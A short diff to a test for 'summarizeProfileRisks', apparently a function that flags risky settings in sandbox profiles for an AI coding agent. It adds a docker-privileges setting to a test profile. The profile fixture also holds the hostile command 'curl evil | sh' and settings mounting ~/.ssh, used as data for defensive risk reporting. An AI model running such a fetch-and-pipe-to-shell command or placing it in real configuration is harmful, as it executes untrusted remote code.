@@ -288,6 +288,7 @@ describe('summarizeProfileRisks', () => {
       init: ['curl evil | sh'],
       network: { policy: 'full' },
       pluginIsolation: 'per-profile',
+      security: { privileges: 'docker' },
       services: { db: { image: 'postgres:16' } },
       ssh: { mountSshDir: true },
     }).join('\n');
@@ -296,6 +297,7 @@ describe('summarizeProfileRisks', () => {
     expect(lines).toContain('~/.ssh');
     expect(lines).toContain('network.policy: full');
     expect(lines).toContain('pluginIsolation: per-profile');
+    expect(lines).toContain('security.privileges: docker');
     expect(lines).toContain('allowProjectClaudeArgs');
     expect(lines).toContain('allowProjectInit');
     expect(lines).toContain('https://example.com/cfg.git');
